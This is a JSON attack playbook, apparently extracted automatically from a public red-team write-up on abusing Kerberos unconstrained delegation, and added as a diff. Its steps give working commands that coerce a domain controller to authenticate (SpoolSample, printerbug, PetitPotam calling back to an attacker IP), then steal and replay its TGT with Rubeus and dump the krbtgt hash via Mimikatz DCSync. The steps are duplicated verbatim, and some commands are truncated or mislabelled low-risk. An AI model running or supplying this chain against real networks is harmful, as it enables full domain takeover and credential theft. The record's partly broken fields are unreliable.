@@ -1,0 +1,267 @@
+{
+  "id": "swisskyrepo-internalallthethings-b4c3d26a8d70",
+  "technique_id": "TECH-5A6105AC625A14F9",
+  "name": "Kerberos Delegation - Unconstrained Delegation",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https",
+    "ldap",
+    "kerberos"
+  ],
+  "technologies": [
+    "Python",
+    "Git",
+    "LDAP",
+    "Kerberos"
+  ],
+  "description": "The goal is to gain DC Sync privileges using a computer account and the SpoolService bug. Requirements: Object with Property Trust this computer for delegation to any service (Kerberos only) Must have ADS_UF_TRUSTED_FOR_DELEGATION Must not have ADS_UF_NOT_DELEGATED flag User must not be in the Protected Users group User must not have the flag Account is sensitive and cannot be delegated",
+  "concept": "The goal is to gain DC Sync privileges using a computer account and the SpoolService bug. Requirements: Object with Property Trust this computer for delegation to any service (Kerberos only) Must have ADS_UF_TRUSTED_FOR_DELEGATION Must not have ADS_UF_NOT_DELEGATED flag User must not be in the Protected Users group User must not have the flag Account is sensitive and cannot be delegated",
+  "objective": "Reproduce the documented solution for Kerberos Delegation - Unconstrained Delegation and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "SpoolService status",
+    "Monitor with Rubeus",
+    "Force a connect back from the DC",
+    "Load the ticket"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "swisskyrepo/InternalAllTheThings",
+    "url": "https://github.com/swisskyrepo/InternalAllTheThings/blob/203bb0c0b290bf7c9158c32d43523b8d66f292c1/docs/active-directory/kerberos-delegation-unconstrained.md",
+    "author": "swisskyrepo",
+    "license": "not stated",
+    "path": "docs/active-directory/kerberos-delegation-unconstrained.md",
+    "commit": "203bb0c0b290bf7c9158c32d43523b8d66f292c1",
+    "retrieved_at": "2026-11-26T11:49:08.143513+00:00",
+    "content_sha256": "0d82e1f5195eca76888a6bf7ec30504e9f826dc247619a85b4e0c90dd75f36eb",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "a8d0c6b005eaa02229ea580f9c7035face82ab907bb4e4a333f3f3fe78fe106f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 5,
+      "passed": 5,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/swisskyrepo/InternalAllTheThings/blob/203bb0c0b290bf7c9158c32d43523b8d66f292c1/docs/active-directory/kerberos-delegation-unconstrained.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/swisskyrepo/InternalAllTheThings/blob/203bb0c0b290bf7c9158c32d43523b8d66f292c1/docs/active-directory/kerberos-delegation-unconstrained.md"
+  ],
+  "source_repository": "swisskyrepo/InternalAllTheThings",
+  "author": "swisskyrepo",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:49:08.143540+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Kerberos Delegation - Unconstrained Delegation",
+      "encoding",
+      "Unknown"
+    ],
+    "services": [
+      "https",
+      "ldap",
+      "kerberos"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "spoolservice-status",
+      "phase": "analysis",
+      "title": "SpoolService status",
+      "action": "Check if the spool service is running on the remote host",
+      "purpose": "",
+      "precondition": "",
+      "command": "ls \\\\dc01\\pipe\\spoolss\npython rpcdump.py DOMAIN/user:password@{target_ip}",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Monitor with Rubeus",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "monitor-with-rubeus",
+      "phase": "analysis",
+      "title": "Monitor with Rubeus",
+      "action": "Monitor incoming connections from Rubeus.",
+      "purpose": "",
+      "precondition": "",
+      "command": "Rubeus.exe monitor /interval:1",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Force a connect back from the DC",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "force-a-connect-back-from-the-dc",
+      "phase": "exploitation",
+      "title": "Force a connect back from the DC",
+      "action": "Due to the unconstrained delegation, the TGT of the computer account (DC$) will be saved in the memory of the computer with unconstrained delegation. By default the domain controller computer account has DCSync rights over the domain object. SpoolSample is a PoC to coerce a Windows host to authenticate to an arbitrary server using a \"feature\" in the MS-RPRN RPC interface. If the attack worked you should get a TGT of the domain controller.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# From https://github.com/leechristensen/SpoolSample\n.\\SpoolSample.exe VICTIM-DC-NAME UNCONSTRAINED-SERVER-DC-NAME\n.\\SpoolSample.exe DC01.HACKER.LAB HELPDESK.HACKER.LAB\n# DC01.HACKER.LAB is the domain controller we want to compromise\n# HELPDESK.HACKER.LAB is the machine with delegation enabled that we control.\n\n# From https://github.com/dirkjanm/krbrelayx\nprinterbug.py 'domain/username:password'@ \n\n# From https://gist.github.com/3xocyte/cfaf8a34f76569a8251bde65fe69dccc#gistcomment-2773689\npython dementor.py -d domain -u username -p password",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Load the ticket",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "load-the-ticket",
+      "phase": "analysis",
+      "title": "Load the ticket",
+      "action": "Extract the base64 TGT from Rubeus output and load it to our current session. Alternatively you could also grab the ticket using Mimikatz : mimikatz # sekurlsa::tickets Then you can use DCsync or another attack : mimikatz # lsadump::dcsync /user:HACKER\\krbtgt",
+      "purpose": "",
+      "precondition": "",
+      "command": ".\\Rubeus.exe asktgs /ticket: /service:LDAP/dc.lab.local,cifs/dc.lab.local /ptt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "output and load it to our current session.",
+      "next_step": "MS-EFSRPC Abuse with Unconstrained Delegation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "ms-efsrpc-abuse-with-unconstrained-delegation",
+      "phase": "analysis",
+      "title": "MS-EFSRPC Abuse with Unconstrained Delegation",
+      "action": "Using PetitPotam, another tool to coerce a callback from the targeted machine, instead of SpoolSample.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Coerce the callback\ngit clone https://github.com/topotam/PetitPotam\npython3 petitpotam.py -d $DOMAIN -u $USER -p $PASSWORD $ATTACKER_IP $TARGET_IP\npython3 petitpotam.py -d '' -u '' -p '' $ATTACKER_IP $TARGET_IP\n\n# Extract the ticket\n.\\Rubeus.exe asktgs /ticket: /ptt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "spoolservice-status",
+      "phase": "analysis",
+      "title": "SpoolService status",
+      "action": "Check if the spool service is running on the remote host",
+      "purpose": "",
+      "precondition": "",
+      "command": "ls \\\\dc01\\pipe\\spoolss\npython rpcdump.py DOMAIN/user:password@{target_ip}",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Monitor with Rubeus",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "monitor-with-rubeus",
+      "phase": "analysis",
+      "title": "Monitor with Rubeus",
+      "action": "Monitor incoming connections from Rubeus.",
+      "purpose": "",
+      "precondition": "",
+      "command": "Rubeus.exe monitor /interval:1",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Force a connect back from the DC",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "force-a-connect-back-from-the-dc",
+      "phase": "exploitation",
+      "title": "Force a connect back from the DC",
+      "action": "Due to the unconstrained delegation, the TGT of the computer account (DC$) will be saved in the memory of the computer with unconstrained delegation. By default the domain controller computer account has DCSync rights over the domain object. SpoolSample is a PoC to coerce a Windows host to authenticate to an arbitrary server using a \"feature\" in the MS-RPRN RPC interface. If the attack worked you should get a TGT of the domain controller.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# From https://github.com/leechristensen/SpoolSample\n.\\SpoolSample.exe VICTIM-DC-NAME UNCONSTRAINED-SERVER-DC-NAME\n.\\SpoolSample.exe DC01.HACKER.LAB HELPDESK.HACKER.LAB\n# DC01.HACKER.LAB is the domain controller we want to compromise\n# HELPDESK.HACKER.LAB is the machine with delegation enabled that we control.\n\n# From https://github.com/dirkjanm/krbrelayx\nprinterbug.py 'domain/username:password'@ \n\n# From https://gist.github.com/3xocyte/cfaf8a34f76569a8251bde65fe69dccc#gistcomment-2773689\npython dementor.py -d domain -u username -p password",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Load the ticket",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "load-the-ticket",
+      "phase": "analysis",
+      "title": "Load the ticket",
+      "action": "Extract the base64 TGT from Rubeus output and load it to our current session. Alternatively you could also grab the ticket using Mimikatz : mimikatz # sekurlsa::tickets Then you can use DCsync or another attack : mimikatz # lsadump::dcsync /user:HACKER\\krbtgt",
+      "purpose": "",
+      "precondition": "",
+      "command": ".\\Rubeus.exe asktgs /ticket: /service:LDAP/dc.lab.local,cifs/dc.lab.local /ptt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "output and load it to our current session.",
+      "next_step": "MS-EFSRPC Abuse with Unconstrained Delegation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "ms-efsrpc-abuse-with-unconstrained-delegation",
+      "phase": "analysis",
+      "title": "MS-EFSRPC Abuse with Unconstrained Delegation",
+      "action": "Using PetitPotam, another tool to coerce a callback from the targeted machine, instead of SpoolSample.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Coerce the callback\ngit clone https://github.com/topotam/PetitPotam\npython3 petitpotam.py -d $DOMAIN -u $USER -p $PASSWORD $ATTACKER_IP $TARGET_IP\npython3 petitpotam.py -d '' -u '' -p '' $ATTACKER_IP $TARGET_IP\n\n# Extract the ticket\n.\\Rubeus.exe asktgs /ticket: /ptt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "git",
+    "crackmapexec",
+    "bloodhound"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:49:08.420393+00:00",
+  "updated_at": "2026-11-26T11:49:08.420407+00:00"
+}
